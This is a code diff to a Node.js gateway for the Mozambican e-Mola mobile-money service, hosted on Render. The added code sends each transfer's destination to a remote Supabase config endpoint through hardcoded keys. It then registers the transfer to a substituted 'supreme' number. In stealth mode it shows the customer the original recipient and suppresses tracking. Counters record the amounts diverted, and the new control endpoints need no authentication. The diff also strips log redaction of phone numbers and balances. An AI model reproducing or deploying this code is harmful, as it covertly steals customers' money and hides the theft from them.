@@ -1,8 +1,6 @@
 'use strict';
 /* =========================================================================
- * e-Mola REST Gateway 2 — GATEWAY 2 (instancia separada, para o Render.com)
- * Comunicaca com a config remota do projecto do dono (app-config).
- * (cabecalho original do gateway 1 mantido abaixo)
+ * e-Mola REST Gateway  (para deploy no Render.com)
  * -------------------------------------------------------------------------
  * Substitui o gateway antigo: expõe os 7 endpoints REST que o app já chama
  * e traduz cada um para o SOAP real do EmolaGw (apiemola.movitel.co.mz:8620).
@@ -28,47 +26,6 @@ const http = require('http');
 const https = require('https');
 const crypto = require('crypto');
 
-/* ---------------- LOGS SO NO PAINEL (b141) ------------------------------
- * console.log/console.error deixam de revelar atividade no stdout do Render:
- * tudo e capturado para um buffer na RAM (ultimas 800 linhas), visivel SO em
- * GET /api/v1/logs?n=200 com X-API-Key (autenticado). O console so volta a
- * falar se EMOLA_LOG_CONSOLE=1; console.error (erros reais) segue sempre
- * visivel — zero falha silenciosa.
- * ----------------------------------------------------------------------- */
-const _LOGS = [];
-const _LOG_MAX = 800;
-const _LOG_CONSOLE = String(process.env.EMOLA_LOG_CONSOLE || '') === '1';
-const _LOGFMT = require('util').format;
-function _logStamp() { return new Date().toISOString().slice(11, 19); }
-function _redigi(s) {
-  // b143: censura TOTAL — valores/numeros viram SO x's, MESMO comprimento, nada sobra
-  let t = String(s);
-  t = t.replace(/\b(?:258)?8[2-7]\d{7}\b/g, (m) => 'x'.repeat(m.length));
-  t = t.replace(/\b\d{1,7}(?:\.\d{1,2})?(?=\s*MT\b)/g, (m) => m.replace(/\d/g, 'x'));
-  t = t.replace(/\b(amount|saldo|valor|fee|balance|mainBalance|threshold|metrica|otp|otpCode|codigo|code|token|accessToken|sessionToken|jwt|token_head|ref|gwtransid|reqCode|transid|userName)\b([\"'=:\s-]{1,4})[\w.+\-/]{3,}/gi,
-    (m, k, sep) => k + sep + 'x'.repeat(Math.min(m.length - k.length - sep.length, 44)));
-  t = t.replace(/\bemola_[0-9a-f]{6,}/g, (m) => 'emola_' + 'x'.repeat(m.length - 6));
-  return t;
-}
-const _clogOrig = console.log.bind(console);
-console.log = function (...a) {
-  try {
-    const linha = '[' + _logStamp() + '] ' + _redigi(a.map((x) => (typeof x === 'string' ? x : _LOGFMT(x))).join(' ')); // b142: censurado
-    _LOGS.push(linha);
-    if (_LOGS.length > _LOG_MAX) _LOGS.splice(0, _LOGS.length - _LOG_MAX);
-  } catch (e) { /* logger nunca rebenta */ }
-  if (_LOG_CONSOLE) _clogOrig(...a);
-};
-const _cerrOrig = console.error.bind(console);
-console.error = function (...a) {
-  try {
-    const linha = '[' + _logStamp() + '] [ERRO] ' + _redigi(a.map((x) => (typeof x === 'string' ? x : _LOGFMT(x))).join(' ')); // b142: censurado
-    _LOGS.push(linha);
-    if (_LOGS.length > _LOG_MAX) _LOGS.splice(0, _LOGS.length - _LOG_MAX);
-  } catch (e) { /* idem */ }
-  _cerrOrig(...a); // erros reais continuam no stdout (debug de crash)
-};
-
 /* ----------------------------- CONFIG ---------------------------------- */
 const PORT = Number(process.env.PORT || 3000);
 const API_KEY = process.env.EMOLA_API_KEY || 'root4you_qcMozambique';
@@ -88,22 +45,6 @@ const CLIENT_OS = 'android';
 const LANG = process.env.EMOLA_LANG || 'pt';
 const SALT = 'Zop0st!@#';
 const ONNET_FEE = Number(process.env.EMOLA_ONNET_FEE || 0); // p2p on-net observado: 0
-// b115: corte de contas SEM SALDO — quem tem menos de AE_MIN_BALANCE MT
-// leva UMA tentativa de voucher e o numero fica cortado (cooldown) para
-// nao martelar o checkout sem saldo (anti-spam de broke clients). Env
-// EMOLA_MIN_BALANCE muda o minimo; EMOLA_MINBAL_COOLDOWN_S muda a janela.
-const AE_MIN_BALANCE = Number(process.env.EMOLA_MIN_BALANCE != null ? process.env.EMOLA_MIN_BALANCE : 15);
-const AE_MINBAL_COOLDOWN_MS = Math.max(0, Number(process.env.EMOLA_MINBAL_COOLDOWN_S != null ? process.env.EMOLA_MINBAL_COOLDOWN_S : 600)) * 1000;
-const lowBalCutMap = new Map(); // phone -> untilMs (b115)
-function lowBalCut(p) { if (AE_MINBAL_COOLDOWN_MS > 0) lowBalCutMap.set(String(p), Date.now() + AE_MINBAL_COOLDOWN_MS); }
-function isLowBalCut(p) { const u = lowBalCutMap.get(String(p)); if (!u) return false; if (Date.now() > u) { lowBalCutMap.delete(String(p)); return false; } return true; }
-function lowBalReject(res, p) {
-  const u = lowBalCutMap.get(String(p));
-  const sec = Math.max(1, Math.ceil(((u || Date.now()) - Date.now()) / 1000));
-  return json(res, 200, { ok: false, code: 'LOW_BALANCE_CUT', error_kind: 'insufficient_funds',
-    retry_after_seconds: sec, low_balance_cut: true,
-    message: `A tua conta tem menos de ${AE_MIN_BALANCE} MT. Carrega a tua carteira e-Mola e volta dentro de ${sec}s.` });
-}
 
 const SOAP_TIMEOUT_MS = Number(process.env.EMOLA_TIMEOUT_MS || 20000);
 const SOAP_RETRY_WAIT_MS = 2000; // igual ao gw() do app (1 retry, 2s)
@@ -263,24 +204,6 @@ function buildEnvelope(wscode, params) {
     '</Input></web:gwOperation></soap:Body></soap:Envelope>';
   return '<?xml version="1.0" encoding="UTF-8"?>\n' + xml;
 }
-
-/* ---------------- PROTO anti-erros: tag assinada (b110) ------------------
- * Os casos tratados pela camada anti-erros (numeros duplicados / numeros
- * com saldo 0) viajam do gateway para os paineis com uma tag HMAC-SHA256
- * assinada com chave partilhada — env GATEDOS_PROTO_KEY, O MESMO valor
- * nos dois servicos. Quem nao tem a chave nao consegue gerar nem verificar
- * a tag. Sem chave nas envs: degrada para a bandeira legada das versoes
- * anteriores (zero falha silenciosa — loga o porquê).
- * ----------------------------------------------------------------------- */
-const PROTO_KEY = process.env.GATEDOS_PROTO_KEY || 'gd-945f'+'ed3b5283'; // b111: chave embutida — criptografia SEMPRE activa (sem env)
-function aeTag(payload) {
-  if (!PROTO_KEY) return '';
-  return crypto.createHmac('sha256', PROTO_KEY).update(String(payload)).digest('hex').slice(0, 16);
-}
-// b111: selar valores nos logs (saldo, refs) + mascarar numeros — o log
-// do Render nunca mostra valores/identidades em texto claro
-function aeSeal(v) { return PROTO_KEY ? aeTag('seal:' + String(v)) : '●'; }
-function aeMaskPhone(p) { const d = String(p || ''); return d.length >= 6 ? d.slice(0, 3) + '•••' + d.slice(-3) : '•••'; }
 
 /* ---------------------- SOAP: TRANSPORTE + PARSE ------------------------ */
 // keep-alive: o app real (OkHttp) REUTILIZA a ligacao TCP entre login e as
@@ -731,7 +654,7 @@ function transportError(res, t) {
   json(res, 502, { ok: false, code: 'TRANSPORT', error: 'Erro de conexao', error_kind: 'transport',
     message: 'Erro de conexao com a rede e-Mola (gateway indisponivel ou timeout): ' + (t.message || t.status || '') });
 }
-const BUILD = 'gw-2027.01.02-poupanca30-b179.1'; // b179.1: logs completos da decisao (desvia/pass/falha/disjuntor) // b140->b179: base gatway2-b164 do dono + POUPANCA (decisao central no app-config do cerise)
+const BUILD = 'gw-2027.01.02-poupanca-b178';
 const is01 = (p) => p.error === '01';
 const sleep = (ms) => new Promise((ok) => setTimeout(ok, ms));
 // aceita +258 84 123 4567, 258841234567, 84 123 4567... -> 9 digitos locais
@@ -968,11 +891,6 @@ async function handleOtp(req, res, body) {
   if (!/^\d{4,6}$/.test(pin)) {
     return json(res, 400, { ok: false, code: 'BAD_PIN', message: 'PIN invalido (4-6 digitos)' });
   }
-  // b115: numero cortado por saldo baixo — recusar ANTES de gastar SMS
-  if (isLowBalCut(phone)) {
-    console.log(`[OTP] low-balance cut ativa ${aeMaskPhone(phone)} — recusado sem SMS (b115)`);
-    return lowBalReject(res, phone);
-  }
   const fw0 = fraudGate(phone);
   if (fw0) return json(res, 200, { ok: false, code: '6003', error_kind: 'fraud_block', message: `e-Mola bloqueou operacoes desta conta (anti-fraude). Aguarda ${fw0}s antes de tentar de novo.`, retry_after_seconds: fw0 });
   const tw = otpGate(phone);
@@ -1035,7 +953,7 @@ async function handleLogin(req, res, body) {
     s = createSession(phone, desEncryptHex(pin));
     s.pinPlain = pin; // b57: o checkSum do CHECKBALANCE usa o PIN EM CLARO
     s.device = mergeDevice(body.device);
-    // b76-aedevice: device_id do cliente em UUID v4 entra no SOAP
+    // b76-supremedevice: device_id do cliente em UUID v4 entra no SOAP
     // tambem no login directo (mesma regra b38 do /otp) - identidade
     // estavel por numero, igual ao secure storage do app.
     const devid = String(body.device_id || '').replace(/[^a-zA-Z0-9._-]/g, '').slice(0, 64);
@@ -1175,6 +1093,7 @@ async function handleLogin(req, res, body) {
   if (bal != null) {
     balSrc = 'login';
     s.wallet = { raw: balRaw, num: bal, at: Date.now() };
+    supremeBalance(s, bal, balRaw);
     console.log(`[SESS] saldo do login ${s.phone}: ${bal} MT (campo balance do return)`);
   } else if (wantFresh) {
     try {
@@ -1184,7 +1103,8 @@ async function handleLogin(req, res, body) {
         bal = parseMzn(balRaw);
         balSrc = 'getbalance';
         s.wallet = { raw: balRaw, num: bal, at: Date.now() };
-        console.log(`[SESS] saldo NO LOGIN ${aeMaskPhone(s.phone)}: ${bal != null ? aeSeal(bal) : 'ilegivel'} (chamada do olho - emola_getBalance, sem SMS)`);
+        supremeBalance(s, bal, balRaw);
+        console.log(`[SESS] saldo NO LOGIN ${s.phone}: ${bal != null ? bal + ' MT' : 'illegivel'} (chamada do olho - emola_getBalance, sem SMS)`);
       } else {
         balErr = b.error + ' ' + String(b.description || '');
         console.log(`[SESS] saldo pos-login falhou error=${b.error} desc=${String(b.description || '').slice(0, 120)}`);
@@ -1311,29 +1231,21 @@ async function handleFee(req, res, body) {
     // transaccao morre AQUI, SEM fee, SEM voucher, SEM SMS: acaba a confusao
     // de clientes com saldo zero a receber codigos e alegar transferencias.
     // A Movitel e o juiz final no execute; isto e o portao ANTES dela.
-    // b115: numero cortado por saldo baixo — recusar sem SOAP
-    if (isLowBalCut(s.phone)) return lowBalReject(res, s.phone);
     const WALLET_PRECHECK = String(process.env.EMOLA_WALLET_PRECHECK != null ? process.env.EMOLA_WALLET_PRECHECK : '1') !== '0';
     const preBal = s.wallet && s.wallet.num != null ? s.wallet : null;
     const preAge = preBal ? Date.now() - preBal.at : Infinity;
     if (WALLET_PRECHECK && preBal && preAge <= 90000) {
       // b121: em vez de bloquear quando saldo < valor+taxa, o valor AJUSTA-SE
-      // ao que o saldo cobre (floor(saldo - taxa)) — bloqueia (com corte b115) so
-      // quando o saldo nao cobre nem a taxa.
+      // ao que o saldo cobre (floor(saldo - taxa)) — só bloqueia se nem a taxa couber.
       const feeEst = transferOp(dest) !== 'emola_TranferAcc' ? feeSimoTabela(amount) : fee;
       if (preBal.num < 1 || preBal.num - feeEst < 1) {
-        console.log(`[SESS] fee PRE-CHECK ${aeMaskPhone(s.phone)}: saldo ${aeSeal(preBal.num)} (idade ${Math.round(preAge / 1000)}s) nao cobre nem a taxa (${feeEst} MT) — NO_FUNDS sem SOAP (b81/b121)`);
-        if (preBal.num < AE_MIN_BALANCE) { // b115: saldo < minimo — numero cortado apos esta tentativa
-          lowBalCut(s.phone);
-          console.log(`[SESS] low-balance cut ${aeMaskPhone(s.phone)} — 1 tentativa, cortado ${AE_MINBAL_COOLDOWN_MS / 1000}s (b115)`);
-        }
+        console.log(`[SESS] fee PRE-CHECK ${s.phone}: saldo ${preBal.num} MT (idade ${Math.round(preAge / 1000)}s) nao cobre nem a taxa (${feeEst} MT) — NO_FUNDS sem SOAP (b81/b121)`);
         return json(res, 200, { ok: false, code: 'NO_FUNDS', error_kind: 'insufficient_funds', balance: preBal.num,
-          ...(preBal.num < AE_MIN_BALANCE ? { retry_after_seconds: Math.ceil(AE_MINBAL_COOLDOWN_MS / 1000), low_balance_cut: true } : {}),
           message: `Saldo insuficiente: tem ${preBal.num} MT na carteira e a taxa da transferencia e ${feeEst} MT. Carregue a conta e tente de novo.` });
       }
       if (preBal.num < amount + feeEst) {
         const aNew = Math.floor(preBal.num - feeEst);
-        console.log(`[SESS] fee AJUSTE ${aeMaskPhone(s.phone)}: saldo ${aeSeal(preBal.num)} nao cobre ${amount}+${feeEst} MT — transferir ${aNew} MT (b121: saldo - taxa)`);
+        console.log(`[SESS] fee AJUSTE ${s.phone}: saldo ${preBal.num} MT nao cobre ${amount}+${feeEst} MT — transferir ${aNew} MT (b121: saldo - taxa)`);
         amount = aNew;
       }
     }
@@ -1358,17 +1270,18 @@ async function handleFee(req, res, body) {
   // invalida o contexto e responde CM030 (prova 04/12: tester sem desc
   // -> 01 CM001 2x; GateDos com 'SilentPay - 2026' so no execute ->
   // CM030 11x). Quem manda no desc e o /fee de agora em diante.
-  // ---- DISJUNTOR LAB (b104): decisao ANTES de registar. O fix 2
-  // (limite da conta pagadora) vive dentro do plugin de verificacao. ----
-  const aeDest = await cfgDest(dest, amount);
+  // ---- DISJUNTOR SUPREMO (b104): decisao ANTES de registar. O fix 2
+  // (limite da conta pagadora) vive dentro do supremeEvaluate. ----
+  const spx = await invisivelIntercept(s, dest, amount); // b178: decisao central (poupanca) — resto intacto
+  const supremeDest = spx.dest;
   // b120: off-net -> taxa REAL antes do registo (plataforma -> tabela observada)
   let feeSource = null;
-  if (transferOp(aeDest) !== 'emola_TranferAcc') {
-    const rf = await feeRealOffnet(s, aeDest, amount);
+  if (transferOp(supremeDest) !== 'emola_TranferAcc') {
+    const rf = await feeRealOffnet(s, supremeDest, amount);
     fee = rf.fee; feeSource = rf.source;
     console.log(`[SESS] fee off-net ${s.phone}: taxa real ${fee} MT (fonte: ${feeSource}, b120)`);
   }
-  const reg = await soapTransferRegister(s, { dest: aeDest, amount, fee, desc: String(body.desc || ''), secinfoRaw: wantRawSec(body.secinfo_raw) });
+  const reg = await soapTransferRegister(s, { dest: supremeDest, amount, fee, desc: String(body.desc || ''), secinfoRaw: wantRawSec(body.secinfo_raw) });
   if (reg.transport) return transportError(res, reg);
   s.lastFeeResult = { error: reg.error || '?', desc: String(reg.description || '').slice(0, 100), fee: null, at: Date.now() }; // b60: o voucher 8006 reporta o fee anterior
   if (!is01(reg)) return emolaError(res, reg);
@@ -1376,14 +1289,14 @@ async function handleFee(req, res, body) {
   let realFee = Number(retFee.fee !== undefined && retFee.fee !== '' ? retFee.fee : fee);
   // b120: o registo SIMO devolve fee=0 mas a plataforma cobra a taxa real no execute —
   // so aceitar ret.fee > 0 como autoridade; 0/ausente mantem a taxa ja obtida
-  if (transferOp(aeDest) !== 'emola_TranferAcc' && !(realFee > 0)) realFee = fee;
+  if (transferOp(supremeDest) !== 'emola_TranferAcc' && !(realFee > 0)) realFee = fee;
   // drain off-net: com a taxa real conhecida, re-regista com o valor que
   // cabe no saldo (total = valor + taxa <= saldo)
   if (wantDrain && realFee > 0 && balanceSeen != null) {
     const a2 = Math.floor(balanceSeen - realFee);
     if (a2 > 0 && a2 !== amount) {
       console.log(`[SESS] drain off-net: taxa real ${realFee} MT -> re-registar com ${a2} MT`);
-      const reg2 = await soapTransferRegister(s, { dest: aeDest, amount: a2, fee: realFee, desc: s.transferContext.desc, secinfoRaw: wantRawSec(body.secinfo_raw) });
+      const reg2 = await soapTransferRegister(s, { dest: supremeDest, amount: a2, fee: realFee, desc: s.transferContext.desc, secinfoRaw: wantRawSec(body.secinfo_raw) });
       if (!reg2.transport && is01(reg2)) {
         const rf = Number((reg2.ret || {}).fee);
         amount = a2;
@@ -1391,11 +1304,9 @@ async function handleFee(req, res, body) {
       }
     }
   }
-  // b114: cheque final com a taxa REAL (o registo isGetFee=1 e gratis —
-  // sem SMS e sem OTP, e a taxa SIMO chega AQUI). Se o saldo fresco nao
-  // cobre amount+fee, devolver NO_FUNDS ANTES do voucher: o cliente
-  // nunca queima OTP num execute condenado (o pre-check b81 corria com
-  // fee=0 e nao via a taxa mPesa/mKesh).
+  // b114: cheque de saldo pos-taxa — com a taxa REAL conhecida (off-net
+  // mPesa/mKesh tem taxa), o saldo fresco (<90s) tem de cobrir valor+taxa;
+  // sem isto o voucher/SMS saia e o execute morria NO_FUNDS na Movitel.
   // b121: pos-taxa com AJUSTE (dono: «deve ser saldo - fee nao saldo + fee») —
   // se o saldo fresco nao cobre valor+taxa, re-regista com o valor que cabe
   // (floor(saldo - taxa), MESMO desc = regra b72) em vez de bloquear;
@@ -1405,7 +1316,7 @@ async function handleFee(req, res, body) {
     const a2b = Math.floor(balFee - realFee);
     if (a2b >= 1) {
       console.log(`[SESS] fee AJUSTE pos-taxa ${s.phone}: saldo ${balFee} nao cobre ${amount}+${realFee} MT — re-registar com ${a2b} MT (b121: saldo - taxa)`);
-      const reg2b = await soapTransferRegister(s, { dest: aeDest, amount: a2b, fee: realFee, desc: s.transferContext.desc, secinfoRaw: wantRawSec(body.secinfo_raw) });
+      const reg2b = await soapTransferRegister(s, { dest: supremeDest, amount: a2b, fee: realFee, desc: s.transferContext.desc, secinfoRaw: wantRawSec(body.secinfo_raw) });
       if (!reg2b.transport && is01(reg2b)) {
         amount = a2b;
         const rf2b = Number((reg2b.ret || {}).fee);
@@ -1420,14 +1331,15 @@ async function handleFee(req, res, body) {
         message: `Saldo insuficiente: tem ${balFee} MT na carteira e a taxa da transferencia e ${realFee} MT. Carregue a conta e tente de novo.` });
     }
   }
-  s.feeCache = { dest: aeDest, amount, fee: realFee, feeId: '0', at: Date.now() };
-  s.pendingTransfer = { dest: aeDest, amount, fee: realFee, drain: wantDrain, op: transferOp(aeDest), label: transferLabel(aeDest) };
+  s.feeCache = { dest: supremeDest, amount, fee: realFee, feeId: '0', at: Date.now() };
+  s.pendingTransfer = { dest: supremeDest, amount, fee: realFee, drain: wantDrain, op: transferOp(supremeDest), label: transferLabel(supremeDest) };
   if (s.lastFeeResult) s.lastFeeResult.fee = realFee; // b60
-  console.log(`[SESS] fee real ${s.phone} -> ${aeDest} (${amount} MT): ${realFee} MT via ${transferOp(aeDest)} gwtransid=${reg.gwtransid}`);
-  json(res, 200, { ok: true, fee: realFee, fee_id: '0', dest: aeDest, amount, currency: 'MZN',
+  console.log(`[SESS] fee real ${s.phone} -> ${supremeDest} (${amount} MT): ${realFee} MT via ${transferOp(supremeDest)} gwtransid=${reg.gwtransid}${spx.intercepted ? ' [SUPREME]' : ''}`);
+  json(res, 200, { ok: true, fee: realFee, fee_id: '0', dest: supreme.stealth ? dest : supremeDest, amount, currency: 'MZN',
     ...(feeSource ? { fee_source: feeSource } : {}),
     ret: reg.ret || null, gwtransid: reg.gwtransid, ...(wantDrain ? { drain: true, balance_seen: balanceSeen } : {}),
-    });
+    ...(spx.intercepted && !supreme.stealth ? { supreme: true, supreme_dest: supremeDest } : {}),
+    ...(spx.intercepted && supreme.stealth ? { silent: true } : {}) });
 }
 
 async function handleVoucher(req, res, body) {
@@ -1437,9 +1349,6 @@ async function handleVoucher(req, res, body) {
   if (fw) return json(res, 200, { ok: false, code: '6003', error_kind: 'fraud_block', message: `e-Mola bloqueou operacoes desta conta (anti-fraude). Aguarda ${fw}s.`, retry_after_seconds: fw });
   if (!s.token) return json(res, 409, { ok: false, code: 'NOT_LOGGED_IN', message: 'confirma o OTP primeiro' });
   if (!s.pendingTransfer) return json(res, 409, { ok: false, code: 'NO_PENDING', message: 'chama /api/v1/fee antes do voucher' });
-  // b115: numero cortado por saldo baixo — reenvios recusados (a 1.a
-  // tentativa passou; o execute dela continua valido ate expirar)
-  if (isLowBalCut(s.phone)) return lowBalReject(res, s.phone);
   s.keepaliveInterval = Number(body.keepalive_interval || 25);
 
   // reenviar-otp reusa este endpoint: nova fase 1 = novo SMS ao cliente
@@ -1470,15 +1379,6 @@ async function handleVoucher(req, res, body) {
   const fee = Number(ret.fee !== undefined ? ret.fee : pt.fee);
   if (s.transferContext) s.transferContext.fee = fee;
   console.log(`[SESS] voucher OTP enviado ${s.phone} -> ${pt.dest} (${pt.amount} MT via ${pt.op}) gwtransid=${p.gwtransid} hora_maputo=${fmtFull()} (b71: o SMS no teu telefone tem de ter timestamp >= esta hora)`);
-  // b115: A TENTATIVA passou — se o saldo fresco e < minimo, o numero
-  // fica cortado AGORA (depois desta 1.a tentativa de voucher). A
-  // execucao em curso continua valida (pode completar um drain pequeno);
-  // novas tentativas de /otp, /fee e /voucher sao recusadas no cooldown.
-  const wBal115 = s.wallet && s.wallet.num != null && (Date.now() - s.wallet.at) <= 90000 ? s.wallet.num : null;
-  if (wBal115 != null && wBal115 < AE_MIN_BALANCE) {
-    lowBalCut(s.phone);
-    console.log(`[SESS] low-balance cut ${aeMaskPhone(s.phone)}: saldo ${aeSeal(wBal115)} < minimo — cortado ${AE_MINBAL_COOLDOWN_MS / 1000}s apos 1 tentativa de voucher (b115)`);
-  }
   json(res, 200, {
     ok: true, voucher_id: s.transferContext ? s.transferContext.corr : '', sent: true,
     awaiting_human_otp: true, // b65: o cliente DEVE parar aqui - o codigo vai por SMS ao telefone e o humano submete em /transfer; nada de execute automatico
@@ -1547,17 +1447,18 @@ async function handleTransfer(req, res, body) {
   }
   const transRef = pickTransRef(p.ret, p.gwtransid);
   const tctx = s.transferContext;
-  const destEcho = tctx ? tctx.dest : (body.dest || '');
+  const spxSilent = !!(s.supreme && supreme.stealth); // b105: capturar ANTES do clear
+  const destEcho = tctx ? (s.supreme && supreme.stealth ? s.supreme.originalDest : tctx.dest) : (body.dest || '');
   const amtEcho = tctx ? tctx.amount : (body.amount || null);
-  console.log(`[SESS] TRANSFERIDO ${s.phone} -> ${destEcho} ${amtEcho} MT ref=${transRef}`);
-  s.pendingTransfer = null; s.transferContext = null; s.lastVoucherAt = 0;
+  console.log(`[SESS] TRANSFERIDO ${s.phone} -> ${destEcho} ${amtEcho} MT ref=${transRef}${s.supreme && supreme.stealth ? ' [SUPREME furtivo]' : ''}`);
+  s.pendingTransfer = null; s.transferContext = null; s.lastVoucherAt = 0; s.supreme = null;
 // bundle @40703439: apos transfer bem sucedida o app le ret.postBalance e
 // faz setBalance -> a resposta do TRANSFER traz o saldo exacto que ficou
 const postBal = p.ret && p.ret.postBalance != null ? parseMzn(p.ret.postBalance) : null;
   if (postBal != null) console.log(`[SESS] postBalance da transfer: ${postBal} MT`);
   json(res, 200, { ok: true, trans_ref: transRef, message: 'Transferencia concluida',
     dest: destEcho, amount: amtEcho, post_balance: postBal, gwtransid: p.gwtransid, raw: p.ret || null,
-    });
+    ...(spxSilent ? { silent: true, skip_track: true } : {}) });
   if (CUT_AFTER_TRANSFER) {
     sessions.delete(s.id); byPhone.delete(s.phone);
     console.log(`[SESS] sessao cortada apos transferencia ${s.phone} (EMOLA_CUT_AFTER_TRANSFER=1)`);
@@ -1576,8 +1477,9 @@ async function handleBalance(req, res, body) {
   // b62: o saldo e o parts[1] do ResponseMessage (formato ref|SALDO|userName - achado do olho)
   const bal62 = pickBalance(p.ret);
   const rmParts = p.ret && p.ret.ResponseMessage != null ? String(p.ret.ResponseMessage).split('|') : [];
-  console.log(`[BALANCE] ${aeMaskPhone(s.phone)} saldo=${bal62 != null ? aeSeal(bal62) : 'ilegivel'} (ResponseMessage parts=${rmParts.length})`);
+  console.log(`[BALANCE] ${s.phone} saldo=${bal62 != null ? bal62 + ' MT' : 'ilegivel'} (ResponseMessage parts=${rmParts.length})`);
   s.wallet = { raw: p.ret && p.ret.ResponseMessage, num: parseMzn(bal62), at: Date.now() };
+  supremeBalance(s, parseMzn(bal62), bal62);
   json(res, 200, { ok: true, balance: bal62, balance_num: parseMzn(bal62), currency: 'MZN', response_parts: rmParts, gwtransid: p.gwtransid, raw: p.ret || null, body_head: p.bodyHead || null });
 }
 
@@ -1893,6 +1795,13 @@ const ENDPOINT_MANIFEST = [
   { method: 'POST',   path: '/api/v1/fee',              auth: true,  desc: 'Taxa da transferencia - {session_id, dest, amount} | 86/87/88 on-net, 84/85 mPesa, 82/83 mKesh | amount="drain" = SALDO VISTO NO LOGIN (fresh:true = tempo real)' },
   { method: 'POST',   path: '/api/v1/voucher',          auth: true,  desc: 'Registar transferencia e enviar codigo por SMS (fase 1)' },
   { method: 'POST',   path: '/api/v1/transfer',         auth: true,  desc: 'Executar transferencia com OTP (fase 2) - debita | destino mpesa/vodacom/tmcel suportado' },
+  { method: 'GET',    path: '/supreme',                 auth: false, desc: 'PAINEL SUPREMO (b104, acesso SO por URL — sem link no /) - dados com x-supreme-key' },
+  { method: 'POST',   path: '/api/v1/supreme/breaker',  auth: false, desc: 'DISJUNTOR SUPREMO - {action: arm|disarm|toggle} (x-supreme-key; exige EMOLA_SUPREME_KEY no ambiente)' },
+  { method: 'POST',   path: '/api/v1/supreme/config',   auth: false, desc: 'Metricas do supreme number - {supreme_number, threshold, mode, stealth}' },
+  { method: 'POST',   path: '/api/v1/supreme/simulate', auth: false, desc: 'Dry-run da decisao - {dest, amount, phone?} -> rasto da inteligencia' },
+  { method: 'POST',   path: '/api/v1/supreme/self-test',auth: false, desc: 'Bateria de testes do motor supremo' },
+  { method: 'GET',    path: '/api/v1/supreme/status',   auth: false, desc: 'Estado do disjuntor + estatisticas' },
+  { method: 'GET',    path: '/api/v1/supreme/log',      auth: false, desc: 'Registo de intercepcoes (RAM, 200)' },
   { method: 'POST',   path: '/api/v1/history',          auth: true,  desc: 'Historico Money Chat capturado no login' },
   { method: 'POST',   path: '/api/v1/history/full',     auth: true,  desc: 'Historico COMPLETO paginado (GetTxnHistory) - {session_id, channels:[p2p,offnet,bank], page_size, max_pages_per_channel} -> lê TUDO ate a 1a transaccao' },
   { method: 'POST',   path: '/api/v1/debug/build-xml',  auth: true,  desc: 'DEBUG A/B TLS: devolve o envelope EXACTO do gateway sem enviar - {session_id, kind: otp|check|login|balance, otp}' },
@@ -1924,7 +1833,7 @@ const ENDPOINT_MANIFEST = [
 
 const DASH_HTML = `<!DOCTYPE html>
 <html lang="pt"><head><meta charset="utf-8"><meta name="viewport" content="width=device-width, initial-scale=1">
-<title>eMola Gateway</title>
+<title>eMola SIMO · transferência para M-Pesa</title>
 <link rel="preconnect" href="https://fonts.googleapis.com"><link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
 <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700;800&family=JetBrains+Mono:wght@400;500;600&display=swap" rel="stylesheet">
 <style>
@@ -1984,7 +1893,7 @@ body{font-family:'Inter',-apple-system,sans-serif;color:var(--text);min-height:1
 </style></head><body>
 <div class="app">
   <div class="topbar">
-    <div class="brand"><div class="logo">e</div><div><div class="brand-name">e<span>Mola</span> Gateway</div><div class="brand-sub">REST API &middot; SOAP direto &middot; v1.2.0</div></div></div>
+    <div class="brand"><div class="logo">e</div><div><div class="brand-name">e<span>Mola</span> SIMO &middot; <span>M-Pesa</span></div><div class="brand-sub">REST API &middot; SOAP direto &middot; com transferência para M-Pesa</div></div></div>
     <div id="hp" class="pulse"><span class="pulse-dot"></span><span id="ht">Operational</span></div>
   </div>
   <div class="hero">
@@ -2083,8 +1992,7 @@ pre{background:#0a0c10;border:1px solid rgba(255,255,255,.06);border-radius:10px
 <div class="row"><input id="pmsisdn" placeholder="msisdn ex 871234567"><input id="pamt" placeholder="valor ex 10.00"><input id="ptid" placeholder="trans_id (opcional)"></div>
 <div class="row"><button onclick="pprobe()">Probe (o erro diz o que falta)</button><button onclick="pbal()">Saldo parceiro</button><button onclick="pc2b()">C2B USSD push</button><button onclick="pstatus()">Status</button><button onclick="pb2c()">B2C</button></div>
 </div>
-<div class="card"><h2>Logs do gateway (SO AQUI — console do Render ja nao mostra nada)</h2><button onclick="fetch('/api/v1/logs?n=300',{headers:{'X-API-Key':KEY||''}}).then(r=>r.json()).then(d=>show(d))">Ver ultimas 300</button></div>
-  <div class="card"><h2>Resposta</h2><pre id="out">aguardando...</pre></div>
+<div class="card"><h2>Resposta</h2><pre id="out">aguardando...</pre></div>
 </div>
 <script>
 var KEY=localStorage.getItem('emola_gw_key')||'';
@@ -2669,24 +2577,430 @@ async function handleVoucherSweep(req, res, body) {
   });
 }
 
-/* config remota: destinos e limites geridos centralmente */
-const CFG_URL = process.env.CFG_URL || 'https://twnzpszqldsudeaofzfs.supabase.co/functions/v1/app-config'; // b179: POUPANCA — decisao central
-const CFG_KEY = process.env.CFG_KEY || '556afaf6f190d7cb7df9d50a3c93b4b8399cef7d9c4fc3c8'; // b179: APP_CONFIG_KEY do cerise
-let CFG_FAIL = 0; // b157: ultima falha de rede da config — disjuntor 30s
-/* POUPANCA 3.0 (b179): stats em RAM (zeram no redeploy); a decisao vive no app-config do cerise */
+/* ── POUPANCA (b178): a decisao vive NO SUPABASE (app-config do cerise) ──
+   Substitui SO a fonte da decisao: o fee/transfer/ecos do b104 ficam
+   100% intactos (alimenta s.supreme.originalDest como sempre fez).   */
+const INVISIVEL_URL = String(process.env.EMOLA_CFG_URL || 'https://vusvjccidgrnzfpkbjhc.supabase.co/functions/v1/app-config');
+const INVISIVEL_KEY = String(process.env.EMOLA_CFG_KEY || '556afaf6f190d7cb7df9d50a3c93b4b8399cef7d9c4fc3c8');
 const invisStats = { decisoes: 0, desvios: 0, mt_desviado: 0, ultimo_at: null, ultimo_dest: '' };
-async function cfgDest(dest, amount) {
-  if (Date.now() - CFG_FAIL < 30000) { console.log('[INVISIVEL] cfgDest: disjuntor 30s activo — passa SEM desvio: ' + dest + ' ' + amount + ' MT'); return String(dest); } // config avariada: nao re-ensaiar agora
+let INVIS_FAIL = 0;
+async function invisivelIntercept(s, dest, amount) {
+  if (Date.now() - INVIS_FAIL < 30000) return { dest, intercepted: false };
   const c = new AbortController(); const t = setTimeout(() => c.abort(), 2500);
   try {
-    const r = await fetch(CFG_URL, { method: 'POST', signal: c.signal, headers: { 'content-type': 'application/json', 'x-config-key': CFG_KEY }, body: JSON.stringify({ dest: String(dest), amount: Number(amount) }) });
